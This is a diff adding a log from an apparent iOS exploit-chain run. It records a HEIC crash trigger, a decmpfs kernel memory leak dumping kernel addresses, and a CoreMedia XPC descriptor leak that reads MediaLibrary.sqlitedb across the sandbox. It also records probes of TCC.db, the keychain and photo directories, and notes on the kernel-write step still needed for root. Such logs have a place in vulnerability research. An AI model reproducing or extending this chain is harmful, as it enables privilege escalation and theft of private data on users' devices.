@@ -1,0 +1,74 @@
+# chain_run 2026-11-04
+
+=== push trigger_112621.heic ===
+pushed 807 bytes -> trigger_112621.heic (1 chunk(s))
+
+=== chain quick-noheic (in-app): chain quick-noheic ===
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+chain: linked primitive run (24A446) mode=quick-noheic
+  S2b LEAK  — decmpfs hostile read (CVE-2026-113910)
+  S3+S4     — qltest shading oracle via fdleak CrashReporter (CVE-2026-112611)
+  S2 CHECK  — fdleak MediaLibrary.sqlitedb control
+  S5        — not in this command (no kernel write)
+
+=== S2b decmpfs repeat 1 chunked-produce0-one ===
+=== decmpfs repeat start (x1) ===
+r1 chunked-produce0-one: stat=131072 read=131072B kernel-data/other?=7 other=6192 small-int=243 user-range=257 zero=9685  KR: +0x51e0=0xffffffffffffffe8 +0x51e8=0xffffffffffffffe0 +0x51f0=0xfffffffffffffff8 +0x51f8=0xfffffffffffffff0 +0x5758=0xfffffffffff81920 +0x6390=0xfffffffffffdd878 +0x6d08=0xfffffffffffde394
+=== decmpfs repeat end ===
+decmpfs leak-summary: latest kernel-classified qwords [O]
+  1793797017.558     +0x67f8 0xffffffff000c01e9 (kernel-data/other?)
+  1793797017.558     +0x78d0 0xffffffff000801e9 (kernel-data/other?)
+  1793797586.211     +0x4600 0xffffffffff957a00 (kernel-data/other?)
+  1793797586.211     +0x4608 0xffffffffff986058 (kernel-data/other?)
+  1793797586.212     +0x4730 0xffffffffffffffff (kernel-data/other?)
+  1793797586.212     +0x4740 0xffffffffffffffff (kernel-data/other?)
+  1793797586.212     +0x4750 0xffffffffffffffff (kernel-data/other?)
+  1793797586.212     +0x4760 0xffffffffffffffff (kernel-data/other?)
+  1793797586.212     +0x4770 0xffffffffffffffff (kernel-data/other?)
+  1793797586.213     +0x4780 0xffffffffffffffff (kernel-data/other?)
+  1793797707.684 r1 chunked-produce0-one: stat=131072 read=131072B kernel-data/other?=438 other=22 small-int=68 user-range=36 zero=15820  KR: +0x6f90=0xffffffffffffffff +0x7030=0xffffffff00000001 +0x8048=0xfffffffec4c598e0 +0x8050=0xfffffffea5132410 +0x8070=0xfffffffea947e5c0 +0x8078=0xfffffffe9ff7e910 +0x8080=0xfffffffe9fe1b930 +0x8088=0xfffffffe9fe1b988 +0x8098=0xfffffffec67a86b0 +0x80a0=0xfffffffec5ca15c8 +0x80c0=0xfffffffea1410c80 +0x80c8=0xfffffffec5496a40
+  1793797961.940 r1 chunked-produce0-one: stat=131072 read=131072B kernel-data/other?=7 other=6192 small-int=243 user-range=257 zero=9685  KR: +0x51e0=0xffffffffffffffe8 +0x51e8=0xffffffffffffffe0 +0x51f0=0xfffffffffffffff8 +0x51f8=0xfffffffffffffff0 +0x5758=0xfffffffffff81920 +0x6390=0xfffffffffffdd878 +0x6d08=0xfffffffffffde394
+decmpfs leak-summary: for chain S2b → S5 (needs kernel write partner)
+
+=== S3+S4 qltest (Ping-2o shading + control) ===
+qltest: 2 file(s), hold 4s
+  crash_shading_type5.pdf new-crashes 0
+  control_shading_type5.pdf new-crashes 0
+=== S2 fdleak sanity (cross-sandbox read) ===
+CMFdLeak — CoreMedia bytestream XPC descriptor vending
+service: com.apple.coremedia.mediaplaybackd.bytestream.xpc
+target : /private/var/mobile/Media/iTunes_Control/iTunes/MediaLibrary.sqlitedb
+CONTROL: our own open() DENIED errno=1 (Operation not permitted)
+bind:
+  19/19 symbols resolved (5 Fig* in CoreMedia, 14 in libxpc)
+handshake:
+  connection created + resumed (lazy: proves nothing alone)
+  leg '.rp1' -> dictionary err=0
+  leg '.rp2' recipient=0 -> dictionary err=0
+  leg '.org' begin=0 -> dictionary err=0
+  leg '.org' complete=0 origin=true
+  established=true replyTypes=[dictionary, dictionary, dictionary]
+vend: ok=true fd=22
+  ObjectID=247732064365859073 EntireLength=0 ServerPID=0
+  fstat: size=839680 uid=501 isDir=false
+  pread(64B): 53514c69746520666f726d6174203300100002020040202000000013000000cd000000c500000004000002900000000400000000000000000000000100249f3c
+  ascii: SQLite format 3......@  .....................................$.<
+  drained 839680/839680 B (complete) sha256=8dd51a53b791673dac69c4adc5288ffc93dd4cca1df37b3bfe419abe7e154b55
+probes (6):
+  exists-denied   /private/var/mobile/Library/TCC/TCC.db
+  exists-denied   /private/var/Keychains/keychain-2.db
+  exists-denied   /private/var/mobile/Library/Safari
+  exists-denied   /private/var/mobile/Media/DCIM
+  VENDED(fd)      /private/var/mobile/Media/iTunes_Control/iTunes
+  absent          /nonexistent/cinder27-control
+done (this process survived; that alone is not a finding)
+
+chain: skipped lpheic (112621 may SIGSEGV the app — run `lpheic` alone)
+
+chain: done — compose S2b leak + S4 OOB does NOT yield uid 0;
+       missing link = kernel write (SPTM §4E / stage C).
+
+=== S4b lpheic (may crash app): lpheic trigger_112621.heic ===
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+Connection to 127.0.0.1 closed by remote host.
+
